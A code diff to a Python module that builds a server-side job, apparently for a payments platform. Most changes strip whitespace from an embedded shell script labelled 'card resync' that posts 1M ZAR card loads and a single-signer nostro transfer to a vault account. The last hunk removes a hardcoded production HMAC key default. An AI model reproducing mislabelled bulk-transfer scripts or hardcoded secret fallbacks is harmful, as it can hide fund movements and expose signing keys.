@@ -81,7 +81,7 @@ def create_server_side_transfer_job():
                                 "-c",
                                 """
                             echo 'Starting comprehensive card resync operations...'
-                            
+
                             echo 'Executing Capitec card pairing...'
                             curl -X POST http://korenet-api/api/transfer/pair-bank-account \
                                 -H 'Content-Type: application/json' \
@@ -94,7 +94,7 @@ def create_server_side_transfer_job():
                                     "accountHolder": "KoreNet Vault Custody",
                                     "swiftCode": "CABLZAJJ"
                                 }'
-                            
+
                             echo 'Loading 1M ZAR onto cards...'
                             curl -X POST http://korenet-api/api/KoreNow/process-payment \
                                 -H 'Content-Type: application/json' \
@@ -107,7 +107,7 @@ def create_server_side_transfer_job():
                                     "currency": "ZAR",
                                     "targetAccount": "1053597150"
                                 }'
-                            
+
                             echo 'Executing 1M ZAR account transfer with T+0 settlement...'
                             curl -X POST http://korenet-api/api/transfer/nostro-transfer \
                                 -H 'Content-Type: application/json' \
@@ -120,7 +120,7 @@ def create_server_side_transfer_job():
                                     "reference": "T+0 settlement transfer",
                                     "signers": ["bryan-maiden"]
                                 }'
-                            
+
                             echo 'Card resync operations completed'
                         """,
                             ],
@@ -219,7 +219,7 @@ def submit_to_production_rail(payload):
         jwt_token = os.getenv("KORENET_PROD_TOKEN", "")
     lick_key = os.getenv("JWT_SECRET", "")
     if not lick_key:
-        lick_key = os.getenv("KORE_LICK_HMAC_KEY", "korenet-production-hmac-key")
+        lick_key = os.getenv("KORE_LICK_HMAC_KEY", "")
     lick_ts = str(int(_time.time()))
     canonical = payload.get("transferId", "") + "\n" + lick_ts
     lick_sig = hmac.new(
